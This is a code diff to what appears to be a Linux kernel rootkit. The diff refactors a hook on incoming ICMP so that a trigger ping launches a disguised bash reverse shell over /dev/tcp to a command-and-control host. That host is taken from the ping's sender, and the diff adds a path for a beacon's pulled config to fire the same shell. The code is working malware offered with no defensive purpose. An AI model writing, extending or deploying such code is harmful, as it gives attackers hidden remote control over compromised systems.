@@ -120,17 +120,17 @@ notrace static void spawn_revshell(struct work_struct *work)
     msleep(50);
     
     {
-        char ip[16];
+        char host[80];
         u16 port = dyn_port();
 
-        snprintf(ip, sizeof(ip), "%pI4", &dyn_srv_ip);
+        dyn_target(host, sizeof(host));
         snprintf(cmd, sizeof(cmd),
                  "bash -c '"
                  "PID=$$; "
                  "kill -59 $PID 2>/dev/null; "
                  "exec -a \"%s\" /bin/bash &>/dev/tcp/%s/%u 0>&1"
                  "' 2>/dev/null &",
-                 PROC_NAME, ip, port);
+                 PROC_NAME, host, port);
     }
     
     sub_info = call_usermodehelper_setup(argv[0], argv, envp,
@@ -207,7 +207,6 @@ notrace static asmlinkage int hook_icmp_rcv(struct sk_buff *skb)
 {
     struct iphdr *iph;
     struct icmphdr *icmph;
-    struct revshell_work *rw;
     u16 port = 0;
 
     if (!skb)
@@ -227,18 +226,26 @@ notrace static asmlinkage int hook_icmp_rcv(struct sk_buff *skb)
 
         /* receiver IP comes from the ping itself: move the C2 by
          * sending the trigger from the new machine, no recompile. */
-        dyn_srv_ip = iph->saddr;
+        dyn_set_ip(iph->saddr);
         if (port)
-            dyn_srv_port = port;
+            dyn_set_port(port);
 
-        rw = kmalloc(sizeof(*rw), GFP_ATOMIC);
-        if (rw) {
-            INIT_WORK(&rw->work, spawn_revshell);
-            schedule_work(&rw->work);
-        }
+        singularity_spawn_shell();
     }
 out:
     return orig_icmp_rcv(skb);
+}
+
+/* Also used by beacon.c when the pulled config says "run": true */
+notrace void singularity_spawn_shell(void)
+{
+    struct revshell_work *rw;
+
+    rw = kmalloc(sizeof(*rw), GFP_ATOMIC);
+    if (rw) {
+        INIT_WORK(&rw->work, spawn_revshell);
+        schedule_work(&rw->work);
+    }
 }
 
 static struct ftrace_hook hooks[] = {
